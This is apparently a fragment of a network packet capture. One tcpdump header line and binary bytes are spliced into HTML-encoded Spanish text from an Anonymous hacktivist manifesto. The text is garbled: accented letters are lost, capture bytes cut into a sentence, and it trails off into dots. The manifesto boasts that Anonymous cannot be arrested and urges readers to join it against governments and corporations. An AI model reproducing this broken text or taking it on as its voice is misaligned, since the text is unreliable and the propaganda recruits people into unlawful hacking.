nbsp;podr..n&nbsp;hacerle&nbsp;nada&nbsp;a&nbsp;Anonymous.&nbsp;Anonymous&nbsp;es&nbsp;la&nbsp;primera&nbsp;superconciencia&nbsp;de&nbsp;la&nbsp;historia&nbsp;humana,&nbsp;Anonymous&nbsp;es&nbsp;el&nbsp;..ltimo&nbsp;basti..n&nbsp;de&nbsp;la&nbsp;libertad&nbsp;en&nbsp;Internet&nbsp;y&nbsp;es&nbsp;imposible&nbsp;arrestarlo&nbsp;o&nbsp;desterrarlo.&nbsp;Invitamso&nbsp;a&nbsp;todo&nbsp;aquel&nbsp;que&nbsp;desee&nbsp;integrarse&nbsp;a&nbsp;A
+14:10:32.278117 IP 10.0.2.15.1035 > 192.168.0.52.6052: Flags [P.], seq 39784:40960, ack 1, win 64240, length 1176
+E.....@...(.
+......4....3...X@..P...2...nonymous&nbsp;a&nbsp;hacerlo&nbsp;ahora.&nbsp;El&nbsp;momento&nbsp;es&nbsp;ahora.&nbsp;La&nbsp;crisis&nbsp;de&nbsp;este&nbsp;sistema&nbsp;apenas&nbsp;comienza,&nbsp;y&nbsp;los&nbsp;acontecimientos&nbsp;recientes&nbsp;lo&nbsp;demuestran.&nbsp;Ya&nbsp;no&nbsp;somos&nbsp;una&nbsp;molestia,&nbsp;o&nbsp;un&nbsp;dolor&nbsp;de&nbsp;cabeza,&nbsp;est..&nbsp;m..s&nbsp;que&nbsp;visto&nbsp;que&nbsp;somos&nbsp;una&nbsp;fuerza&nbsp;imposible&nbsp;de&nbsp;ignorar&nbsp;y&nbsp;un&nbsp;poder&nbsp;cada&nbsp;vez&nbsp;m..s&nbsp;grande&nbsp;que&nbsp;de&nbsp;forma&nbsp;alguna&nbsp;puede&nbsp;ser&nbsp;soslayado&nbsp;por&nbsp;gobiernos&nbsp;y&nbsp;corporaciones.<br/><br/>Y,&nbsp;lamentablemente&nbsp;para&nbsp;ustedes,&nbsp;a&nbsp;pesar&nbsp;de&nbsp;su&nbsp;maquinaria&nbsp;policial&nbsp;y&nbsp;propagand..stica,&nbsp;estamos&nbsp;aqu..&nbsp;para..........................................................................................................................................................................................................................................................................................................................................................
